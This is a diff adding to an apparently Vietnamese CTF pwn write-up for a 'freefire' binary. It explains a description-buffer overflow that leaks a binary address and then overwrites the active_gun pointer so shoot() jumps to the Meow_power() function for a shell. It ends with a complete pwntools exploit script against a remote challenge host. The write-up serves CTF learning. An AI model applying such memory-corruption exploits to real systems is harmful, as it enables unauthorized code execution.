@@ -338,4 +338,88 @@ p.sendafter(b'Enter new inscription > ', b'A'*0x50)
 
 <img width="450" height="266" alt="Screenshot 2026-12-22 190414" src="https://github.com/user-attachments/assets/6007ba29-472d-4e60-a65a-09af1c87ec5c" />
 
-- Quan sát hàm shoot() em thấy nó sẽ gọi active_gun+40
+
+
+<img width="1308" height="477" alt="Screenshot 2026-12-22 212028" src="https://github.com/user-attachments/assets/836aa3eb-6c56-442d-be0b-ca67e1c4c923" />
+
+- Quan sát hàm shoot(), em thấy khi vào hàm, chương trình sẽ nhảy vào địa chỉ active_gun+40, tức là chỗ chứa súng em đang equiped+40 byte. Theo đúng ban đầu thì nó sẽ nhảy vào hàm pam_pam().
+- Em có thể ghi đè được địa chỉ mà active_gun trỏ tới, vậy nếu em ghi đè active_gun bằng địa chỉ súng equiped+8, thì lúc gọi shoot(), nó sẽ lấy địa chỉ active_gun em đã +8 vô, rồi nó cộng thêm 40 nữa -> Tức là lúc này nó sẽ trỏ tới đầu description.
+- Minh họa:
+
+<img width="818" height="327" alt="Screenshot 2026-12-22 213014" src="https://github.com/user-attachments/assets/69380f5e-d2f2-4a07-8423-ba8aeb95ef07" />
+
+- Em đã ghi địa chỉ ban đầu mà active_gun trỏ tới cộng thêm 8 byte, và đúng là ghi gọi shoot(), cộng thêm 40 nữa là trỏ đúng tới description.
+- Giờ em chỉ cần lấy địa chỉ binary ban đầu leak được cộng thêm 8 và ghi đè vào active_gun(), lúc ghi description mới thì em cũng sẽ đặt địa chỉ Meow_power() ở đầu để khi gọi shoot() thì sẽ nhảy vào và tạo shell
+
+### Overwrite active_weapon
+```
+start_descripton = binary_leak + 8
+p.sendlineafter(b'> ', b'4')
+p.sendafter(b'Enter new inscription > ', p64(exe.sym['Meow_power']) + b'A'*0x48 + p64(start_descripton))
+
+p.sendlineafter(b'> ', b'6')
+```
+
+<img width="706" height="327" alt="Screenshot 2026-12-22 215400" src="https://github.com/user-attachments/assets/29315b59-8f6a-4cb8-a96c-6626c0799ecb" />
+
+- Em chạy thử và đã thành công trỏ tới hàm Meow_power()
+
+<img width="787" height="238" alt="Screenshot 2026-12-22 215541" src="https://github.com/user-attachments/assets/5a57212a-86d7-4930-8742-b83fabcf41ff" />
+
+# Script của em 
+```
+#!/usr/bin/env python3
+
+from pwn import *
+
+exe = ELF('freefire', checksec=False)
+
+context.binary = exe
+
+
+
+if args.LOCAL:
+    p = process([exe.path])
+    if args.GDB:
+        gdb.attach(p,gdbscript='''
+    
+            b*shoot
+            c
+            ''')
+else:
+    p = remote("62.171.183.36", 30013)
+
+### Buy weapon
+p.sendlineafter(b'> ', b'1')
+p.sendlineafter(b'ID > ',b'0')
+p.sendlineafter(b'Slot [0-9] > ', b'9')
+
+### Equiped
+p.sendlineafter(b'> ', b'5')
+p.sendlineafter(b'Equip slot > ', b'9')
+
+### Change description va Leak binary
+p.sendlineafter(b'> ', b'4')
+p.sendafter(b'Enter new inscription > ', b'A'*0x50)
+
+p.sendlineafter(b'> ', b'4')
+p.recvuntil(b'A'*0x50)
+binary_leak = u64(p.recv(6) + b'\0\0')
+exe.address = binary_leak - 0x47c0
+log.info("BINARY LEAK: " + hex(binary_leak))
+log,info("BINARY BASE: " + hex(exe.address))
+p.sendafter(b'Enter new inscription > ', b'A'*0x50)
+
+### Overwrite active_weapon
+start_descripton = binary_leak + 8
+p.sendlineafter(b'> ', b'4')
+p.sendafter(b'Enter new inscription > ', p64(exe.sym['Meow_power']) + b'A'*0x48 + p64(start_descripton))
+
+p.sendlineafter(b'> ', b'6')
+
+
+p.interactive()
+
+
+```
+
